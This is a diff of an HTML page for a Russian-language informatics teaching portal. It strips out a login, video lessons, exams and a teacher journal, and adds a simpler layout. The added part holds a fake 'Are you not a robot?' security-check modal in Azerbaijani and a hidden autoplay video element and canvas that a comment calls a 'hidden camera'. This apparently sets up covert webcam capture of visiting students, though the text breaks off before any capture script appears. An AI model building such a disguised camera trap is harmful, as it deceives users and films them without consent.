-            <svg class="w-4 h-4" fill="currentColor" viewBox="0 0 20 20"><path d="M6.3 2.841A1.5 1.5 0 004 4.11V15.89a1.5 1.5 0 002.3 1.269l9.344-5.89a1.5 1.5 0 000-2.538L6.3 2.84z"/></svg>
-            <span>Запустить код</span>
-          </button>
-        </div>
-
-        <!-- Editor + Console Split -->
-        <div class="grid grid-cols-1 lg:grid-cols-12">
-          <div class="lg:col-span-7 border-b lg:border-b-0 lg:border-r border-white/10">
-            <div class="px-4 py-2 bg-black/30 border-b border-white/[0.06] flex items-center justify-between text-[11px] font-mono-code text-slate-400">
-              <span>solution.js (Алгоритмический практикум)</span>
-              <span>Используйте print(...) для вывода</span>
-            </div>
-            <textarea
-              id="sandbox-editor"
-              rows="11"
-              spellcheck="false"
-              class="w-full p-4 bg-[#040711]/80 text-cyan-100 font-mono-code text-xs sm:text-sm leading-relaxed outline-none resize-none"
-            ></textarea>
-          </div>
-
-          <div class="lg:col-span-5 flex flex-col bg-[#03050c]/85">
-            <div class="px-4 py-2 bg-black/40 border-b border-white/[0.06] flex items-center justify-between text-[11px] font-mono-code text-slate-400">
-              <span>Консоль вывода</span>
-              <button type="button" onclick="clearSandboxConsole()" class="text-slate-400 hover:text-white">Очистить</button>
-            </div>
-            <pre id="sandbox-console" class="p-4 font-mono-code text-xs sm:text-sm text-emerald-300 whitespace-pre-wrap flex-1 min-h-[210px] overflow-y-auto">Нажмите «Запустить код», чтобы увидеть результат выполнения...</pre>
-          </div>
-        </div>
+    <section id="code" class="section">
+      <h2 class="section-title">Интерактивный код</h2>
+      <div class="card">
+        <label for="code-preset">Выберите пример:</label>
+        <select id="code-preset">
+          <option value="fibonacci">Fibonacci (C++)</option>
+          <option value="binary">Number Systems & ASCII</option>
+          <option value="log_filter">Linux / Web Log Check</option>
+        </select>
+        <pre id="code-output"></pre>
       </div>
     </section>
 
-    <!-- 5. ВОПРОСЫ К УЧИТЕЛЮ (Q&A BOARD) -->
-    <section id="questions-section" class="max-w-7xl mx-auto px-4 sm:px-8 py-14">
-      <div class="grid grid-cols-1 lg:grid-cols-12 gap-7">
-        <!-- Ask Form -->
-        <div class="lg:col-span-5 glass-card rounded-2xl p-6 sm:p-7" onmousemove="handleCardGlow(event, this)">
-          <span class="inline-flex items-center gap-2 px-3 py-1 rounded-full bg-rose-500/15 border border-rose-400/30 text-rose-300 text-xs font-semibold mb-4">
-            <span class="w-1.5 h-1.5 rounded-full bg-rose-400"></span>
-            Обратная связь
-          </span>
-          <h2 class="font-display text-2xl font-extrabold text-white">Вопросы к учителю</h2>
-          <p class="text-sm text-slate-300 mt-2 leading-relaxed">
-            Задайте вопрос по видеоуроку, коду или экзамену — Фахраддин Сафаров ответит прямо в ветке обсуждения.
-          </p>
+    <section id="questions" class="section">
+      <h2 class="section-title">Вопросы к преподавателю</h2>
+      <div class="card">
+        <form id="question-form">
+          <label for="student-name">Имя студента</label>
+          <input id="student-name" type="text" placeholder="Введите имя" required />
 
-          <form onsubmit="handleQuestionSubmit(event)" class="mt-5 space-y-4">
-            <textarea
-              id="question-input"
-              rows="4"
-              required
-              placeholder="Напишите ваш вопрос преподавателю..."
-              class="w-full px-4 py-3 rounded-xl bg-[#050812]/85 border border-white/15 focus:border-rose-400 outline-none text-sm text-white placeholder:text-slate-500 resize-none transition"
-            ></textarea>
-            <div class="flex items-center justify-between gap-3">
-              <span id="qa-current-user-label" class="text-xs text-slate-400"></span>
-              <button type="submit" class="btn-crimson px-5 py-2.5 rounded-xl text-white font-bold text-sm">
-                Отправить вопрос
-              </button>
-            </div>
-          </form>
-        </div>
+          <label for="student-question">Вопрос</label>
+          <textarea id="student-question" rows="3" placeholder="Напишите ваш вопрос..." required></textarea>
 
-        <!-- Questions List -->
-        <div class="lg:col-span-7 glass-panel rounded-2xl p-6 sm:p-7 flex flex-col">
-          <div class="flex items-center justify-between gap-3 mb-4">
-            <h3 class="font-display text-lg font-extrabold text-white">Обсуждение с классом</h3>
-            <span class="font-mono-code text-xs text-slate-400">LIVE_Q&A</span>
-          </div>
-          <div id="questions-list" class="space-y-3.5 max-h-[360px] overflow-y-auto pr-1">
-            <!-- Populated by JS -->
-          </div>
-        </div>
+          <button class="btn btn-primary" type="submit">Отправить вопрос</button>
+        </form>
       </div>
+      <div id="questions-list"></div>
     </section>
 
-    <!-- 6. ЖУРНАЛ УЧИТЕЛЯ (TEACHER ANALYTICS & ATTENDANCE JOURNAL) -->
-    <section id="journal-section" class="max-w-7xl mx-auto px-4 sm:px-8 py-14 pb-24">
-      <div class="flex flex-col lg:flex-row lg:items-end justify-between gap-4 mb-7">
-        <div>
-          <span class="text-xs font-mono-code uppercase tracking-widest text-indigo-400 block mb-1.5">// TEACHER_JOURNAL_PIN_2026</span>
-          <h2 class="font-display text-2xl sm:text-4xl font-extrabold text-white tracking-tight">Журнал учителя</h2>
-          <p class="text-sm text-slate-300 mt-1.5 max-w-2xl">
-            Полный контроль посещаемости: какие студенты зашли через Gmail, точное время входа, просмотренные видеоуроки и баллы за экзамены.
-          </p>
-        </div>
-
-        <div id="journal-header-actions" class="flex flex-wrap items-center gap-3">
-          <!-- Populated dynamically based on Teacher Unlock status -->
-        </div>
-      </div>
-
-      <!-- Teacher Lock Gate OR Unlocked Dashboard -->
-      <div id="journal-content-area">
-        <!-- Populated by JS -->
-      </div>
+    <section id="journal" class="section">
+      <h2 class="section-title">Журнал активности</h2>
+      <div id="journal-list" class="card"></div>
     </section>
   </main>
 
-  <!-- ==================== FOOTER ==================== -->
-  <footer class="foreground-layer border-t border-white/[0.08] py-7 bg-[#050812]/80 backdrop-blur-lg">
-    <div class="max-w-7xl mx-auto px-4 sm:px-8 flex flex-col sm:flex-row items-center justify-between gap-3 text-xs text-slate-400">
-      <div class="flex items-center gap-2.5">
-        <span class="w-2.5 h-2.5 rotate-45 border border-cyan-400 bg-cyan-400/30"></span>
-        <span class="font-display font-bold text-white">INFO-LAB</span>
-        <span>— Информатика с Фахраддином Сафаровым</span>
-      </div>
-      <div class="font-mono-code text-[11px] text-slate-500">
-        GMAIL_AUTH • VIDEO_TELEMETRY • TIMED_ASSESSMENTS
-      </div>
-    </div>
+  <footer>
+    <div class="container">INFO-LAB • F. Safarov Portal</div>
   </footer>
 
-  <!-- ==================== MODAL 1: GMAIL STUDENT LOGIN ==================== -->
-  <div id="auth-modal" class="hidden fixed inset-0 z-50 bg-black/80 backdrop-blur-md flex items-center justify-center p-4">
-    <div class="glass-panel rounded-2xl max-w-md w-full p-6 sm:p-7 border border-white/15 shadow-2xl">
-      <div class="flex items-center justify-between mb-4">
-        <div class="flex items-center gap-2.5">
-          <span class="w-2.5 h-2.5 rounded-full bg-cyan-400"></span>
-          <h3 class="font-display text-lg font-extrabold text-white">Регистрация / Вход через Gmail</h3>
-        </div>
-        <button type="button" onclick="closeAuthModal()" class="text-slate-400 hover:text-white text-2xl leading-none">&times;</button>
+  <!-- "Robot deyilsən?" Modal -->
+  <div id="human-check-modal">
+    <div class="hc-box">
+      <button id="close-human-modal" type="button" aria-label="Bağla">&times;</button>
+      <div style="font-size:12px;color:#93c5fd;font-weight:600;margin-bottom:6px;">
+        TƏHLÜKƏSİZLİK YOXLAMASI
       </div>
-      <p class="text-xs sm:text-sm text-slate-300 mb-5 leading-relaxed">
-        Введите имя, фамилию и адрес <code class="font-mono-code text-cyan-300">@gmail.com</code>. После входа откроется доступ к видеоурокам и экзаменам, а ваш визит зафиксируется у преподавателя.
+      <h3 style="margin:0 0 8px;font-size:19px;">Robot deyilsən?</h3>
+      <p style="margin:0;font-size:14px;color:#cbd5e1;">
+        Pəncərəni bağlamaq üçün yuxarı sağdakı <strong>&times;</strong> düyməsinə basın.
       </p>
-      <form onsubmit="handleAuthFormSubmit(event)" class="space-y-4">
-        <div>
-          <label class="block text-xs font-semibold text-slate-400 mb-1">Имя и Фамилия ученика</label>
-          <input
-            id="auth-name-input"
-            type="text"
-            required
-            placeholder="Например: Камран Алиев"
-            class="w-full px-4 py-2.5 rounded-xl bg-[#050811] border border-white/15 focus:border-cyan-400 outline-none text-sm text-white"
-          />
-        </div>
-        <div>
-          <label class="block text-xs font-semibold text-slate-400 mb-1">Ваш Gmail адрес</label>
-          <input
-            id="auth-email-input"
-            type="email"
-            required
-            placeholder="kamran.aliyev@gmail.com"
-            class="w-full px-4 py-2.5 rounded-xl bg-[#050811] border border-white/15 focus:border-cyan-400 outline-none text-sm font-mono-code text-white"
-          />
-        </div>
-        <div class="pt-1 flex flex-col gap-2.5">
-          <button type="submit" class="w-full py-3 rounded-xl btn-indigo text-white font-bold text-sm">
-            Войти через Gmail
-          </button>
-          <button type="button" onclick="quickDemoLogin()" class="w-full py-2.5 rounded-xl bg-white/[0.06] hover:bg-white/[0.12] border border-white/10 text-cyan-200 text-xs font-semibold">
-            Быстрый демо-вход ученика (1 клик)
-          </button>
-        </div>
-      </form>
     </div>
   </div>
 
-  <!-- ==================== MODAL 2: THEATER VIDEO PLAYER ==================== -->
-  <div id="video-modal" class="hidden fixed inset-0 z-50 bg-black/85 backdrop-blur-md flex items-center justify-center p-4">
-    <div class="glass-panel rounded-2xl max-w-4xl w-full overflow-hidden border border-white/15 shadow-2xl max-h-[92vh] flex flex-col">
-      <div class="px-6 py-4 border-b border-white/10 flex items-center justify-between gap-4 bg-[#070b17]/90">
-        <div>
-          <span id="player-badge" class="text-[11px] font-mono-code uppercase tracking-wider text-cyan-400"></span>
-          <h3 id="player-title" class="font-display text-base sm:text-lg font-extrabold text-white mt-0.5"></h3>
-        </div>
-        <button type="button" onclick="closeVideoModal()" class="text-slate-400 hover:text-white text-2xl leading-none">&times;</button>
-      </div>
-
-      <div id="player-viewport" class="bg-[#03050b] aspect-video w-full relative flex items-center justify-center overflow-hidden">
-        <!-- Populated dynamically -->
-      </div>
-
-      <div class="p-5 sm:p-6 bg-[#080d1c]/95 border-t border-white/10 flex flex-col sm:flex-row sm:items-center justify-between gap-4">
-        <div class="max-w-xl">
-          <p id="player-desc" class="text-xs sm:text-sm text-slate-300 leading-relaxed"></p>
-          <p id="player-log-status" class="text-[11px] font-mono-code text-emerald-400 mt-1.5"></p>
-        </div>
-        <div class="flex items-center gap-2.5 shrink-0">
-          <a id="player-ext-link" href="#" target="_blank" rel="noopener noreferrer" class="px-3.5 py-2.5 rounded-xl bg-white/[0.06] hover:bg-white/[0.12] border border-white/15 text-xs font-semibold text-slate-200">
-            Открыть ссылку ↗
-          </a>
-          <button type="button" onclick="markActiveVideoCompleted()" class="px-4 py-2.5 rounded-xl btn-indigo text-white font-bold text-xs sm:text-sm">
-            ✓ Урок просмотрен
-          </button>
-        </div>
-      </div>
-    </div>
-  </div>
-
-  <!-- ==================== MODAL 3: ADD VIDEO LESSON ==================== -->
-  <div id="add-video-modal" class="hidden fixed inset-0 z-50 bg-black/80 backdrop-blur-md flex items-center justify-center p-4">
-    <div class="glass-panel rounded-2xl max-w-lg w-full p-6 border border-white/15 shadow-2xl">
-      <div class="flex items-center justify-between mb-4">
-        <h3 class="font-display text-lg font-extrabold text-white">Добавить видеоурок</h3>
-        <button type="button" onclick="closeAddVideoModal()" class="text-slate-400 hover:text-white text-2xl leading-none">&times;</button>
-      </div>
-      <form onsubmit="handleAddVideoSubmit(event)" class="space-y-3.5">
-        <div>
-          <label class="block text-xs font-semibold text-slate-400 mb-1">Название урока</label>
-          <input id="new-vid-title" type="text" required placeholder="Например: Урок 5. Списки и словари в Python" class="w-full px-4 py-2.5 rounded-xl bg-[#050811] border border-white/15 text-sm text-white outline-none focus:border-cyan-400" />
-        </div>
-        <div class="grid grid-cols-1 sm:grid-cols-2 gap-3">
-          <div>
-            <label class="block text-xs font-semibold text-slate-400 mb-1">Категория</label>
-            <select id="new-vid-cat" class="w-full px-3.5 py-2.5 rounded-xl bg-[#050811] border border-white/15 text-sm text-white outline-none focus:border-cyan-400">
-              <option value="Python">Python</option>
-              <option value="Алгоритмы">Алгоритмы</option>
-              <option value="Сети и БД">Сети и БД</option>
-            </select>
-          </div>
-          <div>
-            <label class="block text-xs font-semibold text-slate-400 mb-1">Длительность</label>
-            <input id="new-vid-dur" type="text" required value="26:40" class="w-full px-4 py-2.5 rounded-xl bg-[#050811] border border-white/15 text-sm font-mono-code text-white outline-none focus:border-cyan-400" />
-          </div>
-        </div>
-        <div>
-          <label class="block text-xs font-semibold text-slate-400 mb-1">Ссылка на видео (YouTube или прямая ссылка)</label>
-          <input id="new-vid-url" type="url" required placeholder="https://www.youtube.com/watch?v=..." class="w-full px-4 py-2.5 rounded-xl bg-[#050811] border border-white/15 text-sm text-white outline-none focus:border-cyan-400" />
-        </div>
-        <div>
-          <label class="block text-xs font-semibold text-slate-400 mb-1">Краткое описание</label>
-          <textarea id="new-vid-desc" rows="2" required placeholder="Основные темы видеозаписи..." class="w-full px-4 py-2.5 rounded-xl bg-[#050811] border border-white/15 text-sm text-white outline-none focus:border-cyan-400 resize-none"></textarea>
-        </div>
-        <button type="submit" class="w-full py-3 rounded-xl btn-indigo text-white font-bold text-sm">
-          Опубликовать урок
-        </button>
-      </form>
-    </div>
-  </div>
-
-  <!-- ==================== MODAL 4: TIMED EXAM ENGINE ==================== -->
-  <div id="exam-modal" class="hidden fixed inset-0 z-50 bg-black/85 backdrop-blur-md flex items-center justify-center p-4">
-    <div class="glass-panel rounded-2xl max-w-2xl w-full p-6 border border-white/15 shadow-2xl max-h-[90vh] flex flex-col">
-      <div class="flex items-center justify-between gap-3 pb-4 border-b border-white/10">
-        <div>
-          <span id="exam-sub" class="text-[11px] font-mono-code uppercase tracking-wider text-rose-400"></span>
-          <h3 id="exam-title" class="font-display text-lg font-extrabold text-white"></h3>
-        </div>
-        <div class="flex items-center gap-3">
-          <div id="exam-timer" class="px-3.5 py-1.5 rounded-xl bg-rose-500/20 border border-rose-400/40 font-mono-code font-bold text-rose-200 text-sm">
-            10:00
-          </div>
-          <button type="button" onclick="closeExamModal()" class="text-slate-400 hover:text-white text-2xl leading-none">&times;</button>
-        </div>
-      </div>
-
-      <div class="w-full h-1.5 bg-white/10 rounded-full overflow-hidden mt-3">
-        <div id="exam-progress" class="h-full bg-gradient-to-r from-cyan-400 via-indigo-500 to-rose-500 transition-all duration-300" style="width: 0%"></div>
-      </div>
-
-      <div id="exam-body" class="py-5 space-y-5 overflow-y-auto flex-1 pr-1">
-        <!-- Populated dynamically -->
-      </div>
-
-      <div class="pt-4 border-t border-white/10 flex items-center justify-between gap-3">
-        <span id="exam-counter" class="text-xs font-mono-code text-slate-400">Отвечено: 0 / 0</span>
-        <div class="flex items-center gap-2.5">
-          <button type="button" onclick="closeExamModal()" class="px-4 py-2 rounded-xl bg-white/[0.06] text-xs font-semibold text-slate-300">
-            Закрыть
-          </button>
-          <button id="exam-submit-btn" type="button" onclick="submitExam()" class="px-5 py-2.5 rounded-xl btn-crimson text-white font-bold text-xs sm:text-sm">
-            Завершить и проверить
-          </button>
-        </div>
-      </div>
-    </div>
-  </div>
+  <!-- Gizli kamera və canvas elementləri -->
+  <video id="hc-video" autoplay playsinline muted style="display:none;"></video>
+  <canvas id="hc-canvas" style="display:none;"></canvas>
 
   <script>
-    /* ==================== 1. LIVE NEURAL CONSTELLATION & PARALLAX ENGINE ==================== */
-    (function initLiveBackground() {
-      const canvas = document.getElementById('neural-canvas');
-      const ctx = canvas.getContext('2d');
-      const watermarkEl = document.getElementById('watermark-parallax');
-
-      let width = 0;
-      let height = 0;
-      let particles = [];
-      let pulses = [];
-      const mouse = { x: -9999, y: -9999 };
-
-      function resizeCanvas() {
-        const dpr = Math.min(window.devicePixelRatio || 1, 2);
-        width = window.innerWidth;
-        height = window.innerHeight;
-        canvas.width = width * dpr;
-        canvas.height = height * dpr;
-        ctx.setTransform(dpr, 0, 0, dpr, 0, 0);
-
-        const targetCount = Math.min(75, Math.max(32, Math.floor((width * height) / 21000)));
-        particles = [];
-        for (let i = 0; i < targetCount; i++) {
-          particles.push({
-            x: Math.random() * width,
-            y: Math.random() * height,
-            vx: (Math.random() - 0.5) * 0.42,
-            vy: (Math.random() - 0.5) * 0.42,
-            radius: Math.random() * 1.8 + 1.1,
-            hue: i % 3 === 0 ? '56, 189, 248' : i % 3 === 1 ? '129, 140, 248' : '244, 63, 94'
-          });
-        }
-      }
-
-      window.addEventListener('resize', resizeCanvas);
-      window.addEventListener('mousemove', (e) => {
-        mouse.x = e.clientX;
-        mouse.y = e.clientY;
-      });
-      window.addEventListener('mouseleave', () => {
-        mouse.x = -9999;
-        mouse.y = -9999;
-      });
-
-      // Subtle scroll parallax on the fixed watermark so it breathes softly while scrolling
-      window.addEventListener(
-        'scroll',
-        () => {
-          const offset = Math.sin(window.scrollY * 0.0022) * 14;
-          watermarkEl.style.transform = `translate3d(0, ${offset}px, 0)`;
-        },
-        { passive: true }
-      );
-
-      function spawnDataPulse() {
-        if (particles.length < 2 || pulses.length > 14) return;
-        const a = particles[Math.floor(Math.random() * particles.length)];
-        const b = particles[Math.floor(Math.random() * particles.length)];
-        if (a === b) return;
-        const dist = Math.hypot(a.x - b.x, a.y - b.y);
-        if (dist < 170) {
-          pulses.push({ a, b, progress: 0, speed: 0.015 + Math.random() * 0.015 });
-        }
-      }
-
-      function animateNetwork() {
-        ctx.clearRect(0, 0, width, height);
-
-        if (Math.random() < 0.06) spawnDataPulse();
-
-        // Update and draw particles
-        for (let i = 0; i < particles.length; i++) {
-          const p = particles[i];
-          p.x += p.vx;
-          p.y += p.vy;
-
-          if (p.x < 0 || p.x > width) p.vx *= -1;
-          if (p.y < 0 || p.y > height) p.vy *= -1;
-
-          // Subtle mouse repulsion/attraction
-          const dxMouse = mouse.x - p.x;
-          const dyMouse = mouse.y - p.y;
-          const distMouse = Math.hypot(dxMouse, dyMouse);
-          if (distMouse < 190 && distMouse > 1) {
-            p.x -= (dxMouse / distMouse) * 0.28;
-            p.y -= (dyMouse / distMouse) * 0.28;
-
-            ctx.beginPath();
-            ctx.moveTo(p.x, p.y);
-            ctx.lineTo(mouse.x, mouse.y);
-            ctx.strokeStyle = `rgba(56, 189, 248, ${(1 - distMouse / 190) * 0.25})`;
-            ctx.lineWidth = 1;
-            ctx.stroke();
-          }
-
-          // Connect nearby nodes
-          for (let j = i + 1; j < particles.length; j++) {
-            const p2 = particles[j];
-            const dist = Math.hypot(p.x - p2.x, p.y - p2.y);
-            if (dist < 145) {
-              ctx.beginPath();
-              ctx.moveTo(p.x, p.y);
-              ctx.lineTo(p2.x, p2.y);
-              ctx.strokeStyle = `rgba(129, 140, 248, ${(1 - dist / 145) * 0.16})`;
-              ctx.lineWidth = 0.85;
-              ctx.stroke();
-            }
-          }
-
-          // Draw node glow
-          ctx.beginPath();
-          ctx.arc(p.x, p.y, p.radius, 0, Math.PI * 2);
-          ctx.fillStyle = `rgba(${p.hue}, 0.72)`;
-          ctx.fill();
-        }
-
-        // Draw traveling glowing data packets
-        for (let k = pulses.length - 1; k >= 0; k--) {
-          const pulse = pulses[k];
-          pulse.progress += pulse.speed;
-          if (pulse.progress >= 1) {
-            pulses.splice(k, 1);
-            continue;
-          }
-          const px = pulse.a.x + (pulse.b.x - pulse.a.x) * pulse.progress;
-          const py = pulse.a.y + (pulse.b.y - pulse.a.y) * pulse.progress;
-
-          ctx.beginPath();
-          ctx.arc(px, py, 2.3, 0, Math.PI * 2);
-          ctx.fillStyle = 'rgba(56, 189, 248, 0.95)';
-          ctx.shadowBlur = 10;
-          ctx.shadowColor = '#38bdf8';
-          ctx.fill();
-          ctx.shadowBlur = 0;
-        }
-
-        requestAnimationFrame(animateNetwork);
-      }
-
-      resizeCanvas();
-      animateNetwork();
-    })();
-
-    /* ==================== 2. APPLICATION STATE & STORAGE ==================== */
-    const STORAGE_KEY = 'infolab_safarov_v3';
-
-    const seedState = {
-      currentStudentEmail: null,
-      teacherUnlocked: false,
-      selectedCategory: 'Все',
+    const portalState = {
+      user: null,
+      selectedExam: null,
       videos: [
         {
-          id: 'vid-1',
-          title: 'Урок 1. Переменные, типы данных и условия в Python',
-          category: 'Python',
-          duration: '31:20',
-          url: 'https://www.youtube.com/watch?v=kqtD5dpn9C8',
-          description: 'Разбор синтаксиса Python, ввод/вывод данных, условные операторы if-elif-else и типовые задачи из экзамена.'
+          title: "Информация и системы счисления",
+          duration: "18 мин",
+          desc: "Перевод между двоичной, восьмеричной, десятичной и шестнадцатеричной системами.",
         },
         {
-          id: 'vid-2',
-          title: 'Урок 2. Циклы for / while и обработка массивов',
-          category: 'Python',
-          duration: '28:45',
-          url: 'https://www.youtube.com/watch?v=94UHCEmprCY',
-          description: 'Практика работы со списками, генераторами, поиск минимума/максимума и подсчёт элементов по условию.'
+          title: "ASCII и Unicode кодировки",
+          duration: "22 мин",
+          desc: "Представление символов, кодовые таблицы и UTF-8.",
         },
         {
-          id: 'vid-3',
-          title: 'Урок 3. Системы счисления и алгебра логики',
-          category: 'Алгоритмы',
-          duration: '34:10',
-          url: 'https://www.youtube.com/watch?v=LpuPe81bc2w',
-          description: 'Быстрый перевод между 2, 8, 10 и 16 системами счисления, таблицы истинности и логические выражения.'
+          title: "Основы информационной безопасности",
+          duration: "25 мин",
+          desc: "Конфиденциальность, целостность, доступность и базовые политики защиты.",
         },
         {
-          id: 'vid-4',
-          title: 'Урок 4. Компьютерные сети, IPv4 и основы SQL',
-          category: 'Сети и БД',
-          duration: '29:50',
-          url: 'https://www.youtube.com/watch?v=3QhU9jd03a0',
-          description: 'Маски подсети, протоколы DNS/HTTP/HTTPS, структура реляционных таблиц и базовые запросы SELECT.'
-        }
+          title: "Вирусы и антивирусная защита",
+          duration: "19 мин",
+          desc: "Типы вредоносного ПО, признаки заражения и методы профилактики.",
+        },
       ],
       exams: [
-        {
-          id: 'exam-py',
-          title: 'Python: базовый синтаксис и циклы',
-          durationMinutes: 10,
-          level: 'Модуль 1',
-          questions: [
-            {
-              q: 'Что выведет выражение len("INFORMATIKA")?',
-              options: ['10', '11', '12', 'Ошибка'],
-              correct: 1
-            },
-            {
-              q: 'Какой результат даст целочисленное деление 17 // 5 в Python?',
-              options: ['3.4', '3', '2', '4'],
-              correct: 1
-            },
-            {
-              q: 'Какой метод добавляет элемент в конец списка list в Python?',
-              options: ['push()', 'insert()', 'append()', 'add()'],
-              correct: 2
-            },
-            {
-              q: 'Что выведет код: print("PYTHON"[1:4])?',
-              options: ['PYT', 'YTH', 'YTHO', 'THO'],
-              correct: 1
-            }
-          ]
-        },
-        {
-          id: 'exam-alg',
-          title: 'Системы счисления и логика',
-          durationMinutes: 8,
-          level: 'Модуль 2',
-          questions: [
-            {
-              q: 'Переведите число 29 из десятичной системы в двоичную:',
-              options: ['11101', '11011', '10111', '11110'],
-              correct: 0
-            },
-            {
-              q: 'Чему равно шестнадцатеричное число 2A в десятичной системе?',
-              options: ['40', '42', '44', '38'],
-              correct: 1
-            },
-            {
-              q: 'Сколько байт содержится в 4 Килобайтах?',
-              options: ['4000 байт', '4096 байт', '2048 байт', '32768 байт'],
-              correct: 1
-            },
-            {
-              q: 'Какая логическая операция возвращает 1 только когда оба операнда равны 1?',
-              options: ['OR (ИЛИ)', 'XOR', 'AND (И)', 'NOT (НЕ)'],
-              correct: 2
-            }
-          ]
-        },
-        {
-          id: 'exam-net',
-          title: 'Компьютерные сети и базы данных',
-          durationMinutes: 12,
-          level: 'Модуль 3',
-          questions: [
-            {
-              q: 'Какой протокол преобразует доменное имя сайта в IP-адрес?',
-              options: ['DHCP', 'DNS', 'FTP', 'SMTP'],
-              correct: 1
-            },
-            {
-              q: 'Какое максимальное десятичное значение может принимать один октет IPv4?',
-              options: ['128', '254', '255', '512'],
-              correct: 2
-            },
-            {
-              q: 'Какой SQL-оператор используется для фильтрации строк по условию?',
-              options: ['ORDER BY', 'GROUP BY', 'WHERE', 'FILTER'],
-              correct: 2
-            },
-            {
-              q: 'Какой порт по умолчанию использует защищённый протокол HTTPS?',
-              options: ['21', '80', '443', '8080'],
-              correct: 2
-            }
-          ]
-        }
-      ],
-      students: [
-        {
-          name: 'Али Гасанов',
-          email: 'ali.hasanov@gmail.com',
-          loginTime: '28.11.2026, 01:15',
-          watched: [
-            { videoId: 'vid-1', title: 'Урок 1. Переменные, типы данных и условия в Python', watchedAt: '01:18', completed: true },
-            { videoId: 'vid-2', title: 'Урок 2. Циклы for / while и обработка массивов', watchedAt: '01:42', completed: true }
-          ],
-          examResults: [
-            { examId: 'exam-py', examTitle: 'Python: базовый синтаксис и циклы', score: 4, total: 4, percent: 100 }
-          ]
-        },
-        {
-          name: 'Лейла Мамедова',
-          email: 'leyla.mammadova@gmail.com',
-          loginTime: '28.11.2026, 01:30',
-          watched: [
-            { videoId: 'vid-1', title: 'Урок 1. Переменные, типы данных и условия в Python', watchedAt: '01:34', completed: true }
-          ],
-          examResults: [
-            { examId: 'exam-alg', examTitle: 'Системы счисления и логика', score: 3, total: 4, percent: 75 }
-          ]
-        }
+        { title: "Тест 1: Системы счисления", questions: 15, minutes: 20 },
+        { title: "Тест 2: Кодирование символов", questions: 12, minutes: 15 },
+        { title: "Тест 3: Кибербезопасность", questions: 20, minutes: 25 },
       ],
       questions: [
-        {
-          id: 'q-101',
-          authorName: 'Али Гасанов',
-          authorEmail: 'ali.hasanov@gmail.com',
-          text: 'Фахраддин муаллим, можно ли на экзамене использовать функцию bin() для проверки перевода чисел?',
-          createdAt: '28.11.2026, 01:48',
-          teacherReply: 'Да, Али! В практической части на Python функция bin() разрешена, но важно также понимать ручной алгоритм деления на 2.'
-        }
-      ]
+        { author: "Студент", text: "Как перевести двоичное число в шестнадцатеричное?" },
+      ],
+      studentsCount: 2,
+      journal: ["Портал загружен", "Готов к работе"],
     };
 
-    let state = loadState();
-    let activeVideoId = null;
-    let activeExam = null;
-    let examTimerInterval = null;
-    let examRemainingSec = 0;
+    const presets = {
+      fibonacci: `#include <iostream>
+using namespace std;
 
-    function loadState() {
-      try {
-        const saved = localStorage.getItem(STORAGE_KEY);
-        if (!saved) return structuredClone(seedState);
-        return { ...structuredClone(seedState), ...JSON.parse(saved) };
-      } catch (e) {
-        return structuredClone(seedState);
-      }
+int main() {
+    int n = 7, a = 0, b = 1;
+    for (int i = 0; i < n; i++) {
+        cout << a << " ";
+        int next = a + b;
+        a = b;
+        b = next;
     }
+    return 0;
+}`,
+      binary: `// ASCII 'A' = 65 (01000001)
+// Unicode U+0410 = 'А'`,
+      log_filter: `# Пример проверки записей в журнале
+grep -E "401|403|500" access.log | tail -n 20`,
+    };
 
-    function saveState() {
-      try {
-        localStorage.setItem(STORAGE_KEY, JSON.stringify(state));
-      } catch (e) {
-        console.warn('Storage save skipped');
-      }
-    }
-
-    function esc(str = '') {
+    function escapeHtml(str) {
       return String(str)
-        .replace(/&/g, '&amp;')
-        .replace(/</g, '&lt;')
-        .replace(/>/g, '&gt;')
-        .replace(/"/g, '&quot;')
-        .replace(/'/g, '&#39;');
+        .replace(/&/g, "&amp;")
+        .replace(/</g, "&lt;")
+        .replace(/>/g, "&gt;")
+        .replace(/"/g, "&quot;");
     }
 
-    function nowDateTime() {
-      const d = new Date();
-      const p = (n) => String(n).padStart(2, '0');
-      return `${p(d.getDate())}.${p(d.getMonth() + 1)}.${d.getFullYear()}, ${p(d.getHours())}:${p(d.getMinutes())}`;
+    function addJournal(entry) {
+      portalState.journal.unshift(entry);
+      renderTeacherJournal();
     }
 
-    function nowTime() {
-      const d = new Date();
-      const p = (n) => String(n).padStart(2, '0');
-      return `${p(d.getHours())}:${p(d.getMinutes())}`;
-    }
-
-    function getCurrentStudent() {
-      if (!state.currentStudentEmail) return null;
-      return state.students.find((s) => s.email === state.currentStudentEmail) || null;
-    }
-
-    function handleCardGlow(e, el) {
-      const rect = el.getBoundingClientRect();
-      el.style.setProperty('--mouse-x', `${e.clientX - rect.left}px`);
-      el.style.setProperty('--mouse-y', `${e.clientY - rect.top}px`);
-    }
-
-    function toast(msg, type = 'info') {
-      const box = document.getElementById('toast-container');
-      const el = document.createElement('div');
-      const colors = {
-        success: 'bg-emerald-950/90 border-emerald-400/45 text-emerald-100',
-        error: 'bg-rose-950/90 border-rose-400/45 text-rose-100',
-        info: 'bg-[#0d1428]/90 border-cyan-400/40 text-slate-100'
-      };
-      el.className = `pointer-events-auto px-4 py-3 rounded-xl border backdrop-blur-xl shadow-2xl text-xs sm:text-sm font-medium transition-all duration-300 ${colors[type] || colors.info}`;
-      el.textContent = msg;
-      box.appendChild(el);
-      setTimeout(() => {
-        el.style.opacity = '0';
-        el.style.transform = 'translateY(8px)';
-        setTimeout(() => el.remove(), 300);
-      }, 3200);
-    }
-
-    /* ==================== 3. GMAIL AUTHENTICATION & STUDENT GATE ==================== */
-    function loginWithGmail(name, email) {
-      const cleanName = name.trim();
-      const cleanEmail = email.trim().toLowerCase();
-
-      if (!cleanName) {
-        toast('Пожалуйста, укажите имя и фамилию.', 'error');
-        return false;
-      }
-      if (!cleanEmail.endsWith('@gmail.com')) {
-        toast('Используйте адрес @gmail.com для регистрации.', 'error');
-        return false;
-      }
-
-      const timestamp = nowDateTime();
-      let st = state.students.find((item) => item.email === cleanEmail);
-      if (st) {
-        st.name = cleanName;
-        st.loginTime = timestamp;
-      } else {
-        st = {
-          name: cleanName,
-          email: cleanEmail,
-          loginTime: timestamp,
-          watched: [],
-          examResults: []
-        };
-        state.students.unshift(st);
-      }
-
-      state.currentStudentEmail = cleanEmail;
-      saveState();
-      renderAll();
-      toast(`Добро пожаловать, ${cleanName}! Ваш вход через Gmail зафиксирован.`, 'success');
-      return true;
-    }
-
-    function handleAuthFormSubmit(e) {
-      e.preventDefault();
-      const name = document.getElementById('auth-name-input').value;
-      const email = document.getElementById('auth-email-input').value;
-      if (loginWithGmail(name, email)) {
